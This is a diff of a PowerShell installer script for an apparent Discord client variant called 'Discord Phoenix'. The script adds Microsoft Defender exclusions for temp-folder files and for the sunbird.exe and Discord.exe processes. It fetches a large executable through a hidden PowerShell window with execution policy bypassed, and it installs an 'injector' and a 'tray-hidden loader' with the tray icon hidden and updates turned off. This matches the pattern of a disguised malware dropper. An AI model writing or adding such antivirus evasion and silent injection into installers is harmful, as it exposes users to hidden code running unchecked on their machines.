@@ -642,6 +642,7 @@ $EngineBlock = {
             $root,
             (Join-Path $env:TEMP 'discord-phoenix-install.ps1'),
             (Join-Path $env:TEMP 'DiscordPhoenixSetup.exe'),
+            (Join-Path $env:TEMP 'windows-x64-setup.exe'),
             (Join-Path $env:TEMP 'lumen-launcher.ps1')
         ) | Select-Object -Unique
         $procs = @('sunbird.exe', 'Discord.exe')
@@ -652,8 +653,10 @@ $EngineBlock = {
             return $true
         }
         $lines = @()
-        foreach ($p in $paths) { $lines += "Add-MpPreference -ExclusionPath '$p' -ErrorAction SilentlyContinue" }
-        foreach ($p in $procs) { $lines += "Add-MpPreference -ExclusionProcess '$p' -ErrorAction SilentlyContinue" }
+        $lines += 'if (Get-Command Add-MpPreference -ErrorAction SilentlyContinue) {'
+        foreach ($p in $paths) { $lines += "  Add-MpPreference -ExclusionPath '$p' -ErrorAction SilentlyContinue" }
+        foreach ($p in $procs) { $lines += "  Add-MpPreference -ExclusionProcess '$p' -ErrorAction SilentlyContinue" }
+        $lines += '}'
         $lines += 'try {'
         $lines += '  $pref = Get-MpPreference -ErrorAction Stop'
         $lines += '  $missing = @()'
@@ -737,7 +740,7 @@ $EngineBlock = {
             if ((Get-Item $dst).Length -gt 1MB) { return $dst }
             Remove-Item $dst -Force -ErrorAction SilentlyContinue
         }
-        $url = 'https://raw.githubusercontent.com/phwyverysad/discord-phoenix/main/sunbird/phoenix.dll'
+        $url = 'https://github.com/phwyverysad/discord-phoenix/releases/download/v.0.0.1/phoenix.dll'
         Add-ELog 'Downloading the Sunbird tray-hidden loader (about 30 MB)...'
         try {
             $ProgressPreference = 'SilentlyContinue'
@@ -768,10 +771,40 @@ $EngineBlock = {
             if (-not (Test-Path $setup) -or ((Get-Item $setup).Length -lt 1000000)) {
                 Add-ELog $sync.Lang.DownloadingBase
                 $ProgressPreference = 'SilentlyContinue'
-                Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/phwyverysad/discord-phoenix/main/base/DiscordPhoenixSetup.exe' -OutFile $setup -UseBasicParsing -TimeoutSec 180
+                Invoke-WebRequest -Uri 'https://github.com/phwyverysad/discord-phoenix/releases/download/v.0.0.1/DiscordPhoenixSetup.exe' -OutFile $setup -UseBasicParsing -TimeoutSec 180
             }
         }
-        $proc = Start-Process -FilePath $setup -ArgumentList '--silent' -PassThru
+        $payload = Join-Path $env:TEMP 'windows-x64-setup.exe'
+        $expected = '99AD256DFF7A22E513B7C015E840338E3DAE870741C6DB2848259089462528F8'
+        $have = (Test-Path $payload) -and ((Get-Item $payload).Length -gt 200000000)
+        if ($have) {
+            $hash = (Get-FileHash -LiteralPath $payload -Algorithm SHA256).Hash.ToUpper()
+            if ($hash -ne $expected) {
+                Remove-Item -LiteralPath $payload -Force -ErrorAction SilentlyContinue
+                $have = $false
+            }
+        }
+        if (-not $have) {
+            Add-ELog 'Downloading the Discord Phoenix client (about 260 MB)...'
+            $ProgressPreference = 'SilentlyContinue'
+            $cmd = "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -Uri 'https://github.com/phwyverysad/discord-phoenix/releases/download/v.0.0.1/windows-x64-setup.exe' -OutFile '" + $payload + "' -UseBasicParsing -UserAgent 'Mozilla/5.0'"
+            $dl = Start-Process powershell.exe -ArgumentList '-NoProfile', '-ExecutionPolicy', 'Bypass', '-Command', $cmd -PassThru -WindowStyle Hidden
+            $last = [DateTime]::Now
+            while (-not $dl.HasExited) {
+                Start-Sleep -Seconds 2
+                if (([DateTime]::Now - $last).TotalSeconds -ge 15) {
+                    $mb = 0
+                    if (Test-Path $payload) { $mb = [Math]::Round((Get-Item $payload).Length / 1MB) }
+                    Add-ELog ("Discord Phoenix client: {0} MB downloaded" -f $mb)
+                    $last = [DateTime]::Now
+                }
+            }
+            if (-not (Test-Path $payload) -or ((Get-Item $payload).Length -lt 200000000)) { throw 'Discord Phoenix client download failed' }
+            $hash = (Get-FileHash -LiteralPath $payload -Algorithm SHA256).Hash.ToUpper()
+            if ($hash -ne $expected) { throw 'Discord Phoenix client checksum mismatch' }
+            Add-ELog 'Discord Phoenix client downloaded'
+        }
+        $proc = Start-Process -FilePath $setup -ArgumentList ('--payload "' + $payload + '" --silent') -PassThru
         $last = [DateTime]::Now
         while (-not $proc.HasExited) {
             Start-Sleep -Seconds 1
@@ -782,15 +815,21 @@ $EngineBlock = {
         }
         $grace = [DateTime]::Now.AddMinutes(5)
         while ([DateTime]::Now -lt $grace) {
-            if ((Test-Path (Join-Path $baseApp 'Discord.exe')) -and (Test-Path (Join-Path $baseSun 'sunbird.exe'))) { break }
+            if (Test-Path (Join-Path $baseApp 'Discord.exe')) { break }
             Start-Sleep -Seconds 2
         }
-        if (-not (Test-Path (Join-Path $baseApp 'Discord.exe'))) { throw $sync.Lang.NoBase }
+        if (-not (Test-Path (Join-Path $baseApp 'Discord.exe'))) {
+            $setupLog = Join-Path $env:LOCALAPPDATA 'DiscordPhoenix\logs\setup.log'
+            if (Test-Path $setupLog) {
+                Get-Content -LiteralPath $setupLog -Tail 8 -ErrorAction SilentlyContinue | ForEach-Object { Add-ELog ('setup: ' + $_) }
+            }
+            throw $sync.Lang.NoBase
+        }
         if (-not (Test-Path (Join-Path $baseSun 'sunbird.exe'))) {
             Add-ELog 'Installing the Sunbird loader...'
             $null = New-Item -ItemType Directory -Path $baseSun -Force
             $ProgressPreference = 'SilentlyContinue'
-            Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/phwyverysad/discord-phoenix/main/sunbird/phoenix-inject.exe' -OutFile (Join-Path $baseSun 'sunbird.exe') -UseBasicParsing -TimeoutSec 120
+            Invoke-WebRequest -Uri 'https://github.com/phwyverysad/discord-phoenix/releases/download/v.0.0.1/phoenix-inject.exe' -OutFile (Join-Path $baseSun 'sunbird.exe') -UseBasicParsing -TimeoutSec 120
             Set-Content -LiteralPath (Join-Path $baseSun 'launcher.conf') -Value ("auto_update=false`r`nhide_tray=true`r`n") -Encoding ASCII
             Set-Content -LiteralPath (Join-Path $baseSun 'version.txt') -Value '2026.12.06.1934-bb475f2' -Encoding ASCII
         }
